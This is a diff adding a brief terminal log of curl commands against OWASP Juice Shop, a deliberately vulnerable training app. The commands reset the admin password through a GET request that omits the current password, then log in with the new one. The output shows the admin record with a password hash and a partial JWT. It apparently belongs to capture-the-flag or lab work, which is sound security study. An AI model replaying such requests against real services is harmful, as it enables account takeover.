@@ -1,0 +1,7 @@
+$ curl -s -G $URL/rest/user/change-password --data-urlencode new=hacked123 \
+    --data-urlencode repeat=hacked123 -H "Authorization: Bearer $ADMIN_TOKEN"   # без current
+{"user":{"id":1,"username":"","email":"admin@juice-sh.op","password":"6b5e7fab1c26eb98ced96aa5f7cae5d7","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/images/uploads/de...
+[HTTP 200]
+$ curl -s -X POST $URL/rest/user/login ... -d {"email":"admin@juice-sh.op","password":"hacked123"} | head -c 60
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1...
+[HTTP 200]
